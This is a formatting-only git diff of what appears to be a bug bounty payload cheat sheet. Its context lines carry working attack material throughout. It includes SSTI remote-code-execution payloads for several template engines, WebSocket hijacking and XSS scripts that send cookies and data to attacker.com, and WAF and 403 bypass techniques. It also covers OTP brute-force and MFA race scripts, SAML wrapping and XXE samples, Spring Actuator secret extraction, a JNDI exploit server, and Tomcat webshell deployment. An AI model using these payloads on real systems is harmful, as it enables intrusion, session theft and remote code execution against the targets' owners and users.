@@ -218,7 +218,6 @@ SeLeCt * FrOm uSeRs                -- case variation
 
 ### XXE via DOCX/SVG/PDF Upload
 
-
 - SVG: `<image href="file:///etc/passwd" />`
 - DOCX: malicious XML in `word/document.xml` with external entity
 
@@ -430,6 +429,7 @@ ${"freemarker.template.utility.Execute"?new()("id")}  → Freemarker RCE
 ### RCE Payloads by Engine
 
 **Jinja2 (Python/Flask/Django):**
+
 ```python
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 {{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
@@ -437,18 +437,21 @@ ${"freemarker.template.utility.Execute"?new()("id")}  → Freemarker RCE
 ```
 
 **Twig (PHP/Symfony):**
+
 ```php
 {{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
 {{['id']|filter('system')}}
 ```
 
 **Freemarker (Java):**
+
 ```
 ${"freemarker.template.utility.Execute"?new()("id")}
 <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
 ```
 
 **ERB (Ruby on Rails):**
+
 ```ruby
 <%= `id` %>
 <%= system("id") %>
@@ -456,12 +459,14 @@ ${"freemarker.template.utility.Execute"?new()("id")}
 ```
 
 **Spring Thymeleaf:**
+
 ```java
 ${T(java.lang.Runtime).getRuntime().exec('id')}
 __${T(java.lang.Runtime).getRuntime().exec("id")}__::.x
 ```
 
 **EJS (Node.js):**
+
 ```javascript
 <%= process.mainModule.require('child_process').execSync('id') %>
 ```
@@ -556,6 +561,7 @@ WAF bypass techniques compiled from disclosed bug bounty reports, PortSwigger, P
 ### Soft Block Detection (200 OK ≠ Bypass)
 
 WAF vendors often return **HTTP 200 OK with a block page** to confuse attackers:
+
 - Cloudflare JS challenge: `200 OK` + `cf-challenge-form` body
 - F5 BIG-IP: `200 OK` + "The requested URL was rejected" + `Support ID: xxxx`
 - Imperva: `200 OK` + CAPTCHA page + `_Incapsula_Resource`
@@ -565,17 +571,19 @@ WAF vendors often return **HTTP 200 OK with a block page** to confuse attackers:
 **Verdict system in `tools/bypass_403.sh`:**
 
 | Verdict | Meaning | Action |
-|---|---|---|
+| --- | --- | --- |
 | `bypassed` | Status OK + body diverges from block baseline + no vendor signature | Escalate endpoint |
 | `needs_review` | Ambiguous — status looks OK but body unclear | Manual check required |
 | `blocked` | Body matches block signature OR length ≈ block baseline | Keep trying |
 
 **401 and 500 are POSITIVE bypass signals:**
+
 - `401 Unauthorized` = you reached the auth middleware (past WAF edge)
 - `500 Internal Server Error` = payload triggered backend exception (SQLi/SSTI lead)
 - `502/503` = you reached origin (WAF forwarded the request)
 
 **Block baseline:** `bypass_403.sh` samples the target host with a known-bad XSS payload (`/?_waftest=<script>...`) before running probes. It stores the block response length. A bypass probe is only confirmed if:
+
 1. Status ∈ {200, 201, 204, 301, 302, **401, 500, 502, 503**}
 2. Body does NOT match vendor block signatures
 3. Body length diverges from block baseline by >5%
@@ -583,7 +591,7 @@ WAF vendors often return **HTTP 200 OK with a block page** to confuse attackers:
 **WAF Log IDs — also extract them:**
 
 | WAF | Log ID Location | Value for Hunting |
-|---|---|---|
+| --- | --- | --- |
 | Cloudflare | `CF-Ray: 8a3b...-NRT` | PoP code = origin region hint |
 | F5 BIG-IP | Body: `Support ID: 1234567890123456789` | Timestamp encoded in prefix |
 | ModSecurity | Body: `[id "942100"]` | **Rule ID = tells you exactly which rule fired** |
@@ -596,7 +604,7 @@ Log IDs extracted by `tools/bypass_403.sh` and `tools/waf_response_analyzer.py -
 ### 403 Bypass Quick Reference
 
 | Category | Technique | Payload Example |
-|---|---|---|
+| --- | --- | --- |
 | IP spoofing | X-Forwarded-For | `X-Forwarded-For: 127.0.0.1` |
 | IP spoofing | True-Client-IP | `True-Client-IP: 127.0.0.1` |
 | IP spoofing | CF-Connecting-IP | `CF-Connecting-IP: 127.0.0.1` |
@@ -625,7 +633,7 @@ Log IDs extracted by `tools/bypass_403.sh` and `tools/waf_response_analyzer.py -
 ### WAF Fingerprint Signatures
 
 | WAF | Indicator |
-|---|---|
+| --- | --- |
 | Cloudflare | `cf-ray:` header, `__cfduid`/`__cf_bm` cookie, "Attention Required" block page |
 | AWS WAF | 403 with `x-amzn-requestid:`, `x-amzn-trace-id:`, `x-amz-cf-id:` headers |
 | Akamai | `akamai-x-*` headers, "Access Denied" + reference number block page |
@@ -639,7 +647,7 @@ Log IDs extracted by `tools/bypass_403.sh` and `tools/waf_response_analyzer.py -
 ### Vendor-Specific Bypass Table
 
 | WAF | Bypass Vector | How It Works |
-|---|---|---|
+| --- | --- | --- |
 | Cloudflare | `Transfer-Encoding: chunked` + `X-Forwarded-Host: localhost` | Chunked TE confuses CF parser |
 | Cloudflare | Origin IP direct connection | Find via crt.sh/Shodan, bypass WAF entirely |
 | AWS WAF | SQL comment splitting `UN/**/ION SE/**/LECT` | Rule-based scanner misses tokenised payload |
@@ -653,7 +661,7 @@ Log IDs extracted by `tools/bypass_403.sh` and `tools/waf_response_analyzer.py -
 ### Encoding Bypass Reference
 
 | Layer | Original | Encoded | Use Case |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | URL single | `'` | `%27` | Standard URL |
 | URL double | `'` | `%2527` | Decoder runs once on edge |
 | URL triple | `'` | `%25252527` | Aggressive proxy chain |
@@ -672,7 +680,7 @@ Generate all variants with: `tools/waf_encoder.py "<payload>" --class sqli|xss|g
 ### Content-Type Confusion
 
 | Technique | Effect |
-|---|---|
+| --- | --- |
 | Dual Content-Type headers | Backend picks one, WAF picks the other |
 | `application/json` for form data | WAF JSON rules vs form rules differ |
 | `text/plain` with JSON body | Many WAFs skip text/plain body inspection |
@@ -682,7 +690,7 @@ Generate all variants with: `tools/waf_encoder.py "<payload>" --class sqli|xss|g
 ### Multipart Parser Confusion
 
 | Technique | Effect |
-|---|---|
+| --- | --- |
 | Boundary simplification (`boundary=x`) | Strips WebKit fingerprint, evades boundary-pattern rules |
 | Null-byte in boundary (`--x\x00`) | Some parsers truncate at null, others don't |
 | `Content-Disposition: form-data; name="f"; x=filename="shell.aspx"` | Payload hidden in sub-param |
@@ -820,6 +828,7 @@ X-Forwarded-For: legitimate-IP
 The proxy removes `X-Forwarded-For` before the request reaches the backend. Backend sees no XFF → defaults to allowing. WAF already blocked based on real IP, but now the backend has no IP to check.
 
 **Standard hop-by-hop headers (strippable by listing in Connection:):**
+
 ```
 Connection, Keep-Alive, Proxy-Authenticate, Proxy-Authorization,
 TE, Trailer, Transfer-Encoding
@@ -835,7 +844,7 @@ Authorization, Cookie, X-Forwarded-For, X-Real-IP
 Characters that NGINX passes through but the backend treats as a path terminator/separator, causing access control mismatches:
 
 | Backend | NGINX Version | Bypass Chars | Example |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | Node.js/Express | 1.22.0+ | `\xA0` (NBSP) | `/admin\xA0` |
 | Node.js/Express | 1.16.1–1.20.2 | `\xA0`, `\x09`, `\x0C` | `/admin\x09` |
 | Flask/Python | 1.22.0+ | `\x85`, `\xA0` | `/admin\x85` |
@@ -855,12 +864,14 @@ curl 'https://target.com/admin.php/index.php'
 ```
 
 **ModSecurity path confusion:**
+
 ```
 /foo%3f';alert(1);foo=         # %3f = ?, confuses path parser
 /backup%2ebak                  # bypasses .bak extension block rule
 ```
 
 **Spring Boot suffix pattern match (< v5.3):**
+
 ```
 /admin.anything               # matches /admin route (useSuffixPatternMatch=true)
 /admin.json
@@ -882,6 +893,7 @@ Counters are often keyed on exact URL. Small variations reset the counter:
 ```
 
 **Null byte / character variation for email-based counters:**
+
 ```
 /reset-password?email=victim@test.com%00
 /reset-password?email=victim@test.com%0d
@@ -913,6 +925,7 @@ curl --http2-prior-knowledge -d @requests.txt https://target.com/api/otp
 ```
 
 **Timing exploitation:**
+
 ```
 Window reset attack: burst requests timed to arrive just after rate-limit window resets
   → effectively doubles throughput (burst before reset + burst after)
@@ -936,7 +949,7 @@ sqlmap -u "https://target.com/page?id=1" \
 **Complete tamper reference:**
 
 | Script | What It Does | Best For |
-|---|---|---|
+| --- | --- | --- |
 | `apostrophemask` | `'` → UTF-8 full-width `＇` | All |
 | `apostrophenullencode` | `'` → `%00%27` | All |
 | `base64encode` | Base64-encode entire payload | All |
@@ -1005,6 +1018,7 @@ sqlmap -u "https://target.com/page?id=1" \
 ### Tool-Specific WAF Evasion Options
 
 **ffuf:**
+
 ```bash
 # Rate control to avoid triggering rate-limit WAF rules
 ffuf -u https://target.com/FUZZ -w wordlist.txt \
@@ -1030,6 +1044,7 @@ ffuf -u https://target.com/admin -w ips.txt \
 ```
 
 **wfuzz:**
+
 ```bash
 wfuzz -z file,wordlist.txt \
   --hc 403,429 \
@@ -1043,6 +1058,7 @@ wfuzz -z file,headers.txt -H "FUZZ" --hc 403 https://target.com/admin
 ```
 
 **nuclei:**
+
 ```bash
 # Rate limit WAF evasion
 nuclei -u https://target.com \
@@ -1064,7 +1080,7 @@ nuclei -u https://target.com \
 ### Burp Suite Extensions for WAF Bypass
 
 | Extension | Function | Source |
-|---|---|---|
+| --- | --- | --- |
 | **nowafpls** | Insert junk at cursor (JSON/XML/URL/multipart/GraphQL) to push past WAF inspection limit | assetnote/nowafpls |
 | **nowafplsV2** | Auto-inject junk for Active Scanner / DAST runs | irwankusuma/nowafplsV2 |
 | **WAF Bypadd** | Pad requests with dummy data to exceed WAF inspection ceiling | PortSwigger/waf-bypadd |
@@ -1080,6 +1096,7 @@ nuclei -u https://target.com \
 ## WEBSOCKET PAYLOADS
 
 ### IDOR / Auth Bypass
+
 ```javascript
 // Test: subscribe to other user's channel
 {"action": "subscribe", "channel": "user_VICTIM_ID_HERE"}
@@ -1090,6 +1107,7 @@ nuclei -u https://target.com \
 ```
 
 ### Cross-Site WebSocket Hijacking (CSWSH)
+
 ```html
 <!-- Host on attacker site. If no Origin validation, steals victim's WS data. -->
 <script>
@@ -1101,6 +1119,7 @@ ws.onmessage = (e) => fetch('https://attacker.com/?d='+encodeURIComponent(e.data
 ```
 
 ### Test Origin Validation
+
 ```bash
 # Should reject non-target origins. If it doesn't = CSWSH vulnerability
 wscat -c "wss://target.com/ws" -H "Origin: https://evil.com"
@@ -1109,6 +1128,7 @@ wscat -c "wss://target.com/ws" -H "Origin: https://target.com.evil.com"
 ```
 
 ### Injection via WS Messages
+
 ```javascript
 // XSS in chat/notification system
 {"message": "<img src=x onerror=fetch('https://attacker.com?c='+document.cookie)>"}
@@ -1125,6 +1145,7 @@ wscat -c "wss://target.com/ws" -H "Origin: https://target.com.evil.com"
 ## MFA / 2FA BYPASS PAYLOADS
 
 ### Pattern 1: OTP Brute Force (no rate limit)
+
 ```bash
 # Try all 6-digit OTPs
 ffuf -u "https://target.com/api/verify-otp" \
@@ -1141,6 +1162,7 @@ ffuf -u "https://target.com/api/verify-otp" \
 ```
 
 ### Pattern 2: OTP Reuse (token not invalidated)
+
 ```
 1. Request OTP → receive "123456"
 2. Submit OTP correctly → authenticated
@@ -1151,6 +1173,7 @@ ffuf -u "https://target.com/api/verify-otp" \
 ```
 
 ### Pattern 3: Response Manipulation
+
 ```
 Step 1: Enter wrong OTP → intercept response in Burp
 Step 2: Change: {"success": false, "message": "Invalid OTP"} → {"success": true}
@@ -1159,6 +1182,7 @@ Also try: change status code 401 → 200, or change redirect from /failed to /da
 ```
 
 ### Pattern 4: Code Predictability
+
 ```python
 import requests, time
 
@@ -1172,12 +1196,14 @@ for t_offset in range(-30, 31):  # Test ±30 seconds
 ```
 
 ### Pattern 5: Backup Codes Not Rate Limited
+
 ```bash
 # Backup codes are typically 8-character alphanumeric = smaller space than 6-digit TOTP
 # Try brute force on /api/verify-backup-code if no rate limit
 ```
 
 ### Pattern 6: Skip MFA Step (Workflow Bypass)
+
 ```bash
 # After entering username/password, you get a session cookie
 # Test: skip the /mfa/verify step entirely, go directly to /dashboard
@@ -1188,6 +1214,7 @@ for t_offset in range(-30, 31):  # Test ±30 seconds
 ```
 
 ### Pattern 7: Race on MFA Verification
+
 ```python
 import asyncio, aiohttp
 
@@ -1211,6 +1238,7 @@ asyncio.run(race())
 ## SAML ATTACKS
 
 ### Attack 1: XML Signature Wrapping (XSW)
+
 ```xml
 <!-- Original valid assertion: -->
 <saml:Assertion ID="legit">
@@ -1232,6 +1260,7 @@ asyncio.run(race())
 ```
 
 ### Attack 2: Comment Injection in NameID
+
 ```xml
 <!-- Original: user@company.com -->
 <!-- Injected:  -->
@@ -1242,6 +1271,7 @@ asyncio.run(race())
 ```
 
 ### Attack 3: Signature Stripping
+
 ```
 1. Capture SAMLResponse (base64 decode from browser)
 2. Remove or modify the <Signature> element entirely
@@ -1251,6 +1281,7 @@ asyncio.run(race())
 ```
 
 ### Attack 4: XXE in SAML Assertion
+
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -1262,6 +1293,7 @@ asyncio.run(race())
 ```
 
 ### Tools
+
 ```bash
 # SAMLRaider (Burp extension) — most automated XSW testing
 # Install from BApp Store, intercept SAMLResponse, right-click → SAML Raider
@@ -1334,7 +1366,7 @@ Autocomplete on password fields
 These are valid ONLY when combined with a chain that proves real impact:
 
 | Standalone Finding | Chain Required | Result if Chained |
-|---|---|---|
+| --- | --- | --- |
 | Open redirect | + OAuth code theft via redirect_uri abuse | ATO (Critical) |
 | Clickjacking | + sensitive action + working PoC (not just login) — see web2-vuln-classes **CSS Injection** for the opacity-overlay template | Medium |
 | CORS wildcard | + credentialed request exfils user data | High |
@@ -1416,7 +1448,7 @@ Enterprise frameworks ship known-CVE footguns. Recon fingerprints the stack — 
 ### Quick Routing Table
 
 | Fingerprint signal | Jump to | Best case |
-|---|---|---|
+| --- | --- | --- |
 | `X-Application-Context`, `/actuator`, Whitelabel error page | Spring Boot Actuator | Critical (heapdump secrets / env RCE) |
 | Spring app + reflected expression sink | Spring SpEL | Critical (RCE) |
 | Spring Cloud Gateway + `/actuator/gateway` | Spring Cloud Gateway | Critical (RCE) |
@@ -1446,6 +1478,7 @@ done
 ```
 
 **Exploit — heapdump secret extraction (Critical, no auth needed):**
+
 ```bash
 # Download the JVM heap snapshot, then grep live secrets out of it
 curl -s "https://target.com/actuator/heapdump" -o heap.hprof   # often 50-500MB
@@ -1455,6 +1488,7 @@ strings heap.hprof | grep -iE 'password|secret|aws_|api[_-]?key|jdbc:|authorizat
 ```
 
 **Exploit — `/env` write -> RCE (Critical, when POST is allowed on older Boot 1.x/2.x):**
+
 ```bash
 # 1. Point a property at an attacker-controlled XML/YAML to trigger remote bean load
 curl -s "https://target.com/actuator/env" -X POST -H "Content-Type: application/json" \
@@ -1480,6 +1514,7 @@ curl -s "https://target.com/path?x=%24%7B7*7%7D"        # ${7*7} -> 49 = propert
 > **⚠️ `${...}` is a trap.** `${7*7}->49` is usually Spring's property-placeholder / error-page reflection, which does **not** evaluate the `T(...)` operator — `${T(java.lang.Runtime)...}` silently fails. Only a **true SpEL sink** (`#{...}`, or `SpelExpressionParser.parseExpression()` on your input) runs the RCE payloads below. Confirm with `#{7*7}` before burning the 5-minute window on `T()` payloads.
 
 **Exploit (Critical, RCE) — needs a true SpEL `#{...}` / parseExpression sink:**
+
 ```java
 #{T(java.lang.Runtime).getRuntime().exec('id')}
 #{T(java.lang.Runtime).getRuntime().exec(new String[]{"/bin/bash","-c","id"})}
@@ -1501,6 +1536,7 @@ curl -s -o /dev/null -w "%{http_code}\n" "https://target.com/actuator/gateway/ro
 ```
 
 **Exploit (Critical, unauthenticated RCE):**
+
 ```bash
 # 1. Add a route whose filter contains a SpEL payload
 curl -s -X POST "https://target.com/actuator/gateway/routes/poc" \
@@ -1551,11 +1587,13 @@ curl -s "https://target.com/api/x" -H "Content-Type: application/json" -d '{
 ```
 
 **Exploit (Critical, RCE):** stand up a malicious JNDI server, then point `dataSourceName` at it.
+
 ```bash
 # JNDI-Exploit-Kit / rogue-jndi serves an LDAP/RMI ref that returns an RCE gadget
 java -jar JNDIExploit.jar -i ATTACKER_IP
 # dataSourceName -> ldap://ATTACKER_IP:1389/Basic/Command/base64/<payload>
 ```
+
 > **Note:** post-JDK-8u191, attacker JNDI must use a local-classpath gadget (BeanFactory/ELProcessor) instead of remote codebase. **Submittable:** OAST hit + landed gadget (reflected command output / shell). **N/A:** `autoType is not support` returned = blocked, move on.
 
 ---
@@ -1592,6 +1630,7 @@ curl -s "https://target.com/console" | grep -i 'pin\|werkzeug\|interactive'
 
 **Exploit (Critical, RCE) — regenerate the PIN when you also have an LFI / path traversal:**
 The PIN is deterministic from local files. With an LFI primitive (see Path Traversal payloads) read the six inputs, then reproduce the PIN offline:
+
 ```bash
 # Leak the PIN ingredients via LFI:
 #   username       -> /etc/passwd (the user running the app, e.g. www-data)
@@ -1620,6 +1659,7 @@ done   # 200 = authenticated to Manager
 ```
 
 **Exploit A (Critical, RCE) — deploy a JSP webshell WAR:**
+
 ```bash
 # Build a minimal WAR with a cmd JSP, then deploy via the text API
 curl -s -u USER:PASS -T shell.war "https://target.com/manager/text/deploy?path=/poc&update=true"
@@ -1627,6 +1667,7 @@ curl -s "https://target.com/poc/shell.jsp?cmd=id"
 ```
 
 **Exploit B (Critical, RCE) — PUT JSP write, CVE-2017-12615 (Windows, `readonly=false`):**
+
 ```bash
 curl -s -X PUT "https://target.com/poc.jsp/" --data-binary @shell.jsp   # trailing slash bypasses block
 curl -s "https://target.com/poc.jsp?cmd=id"
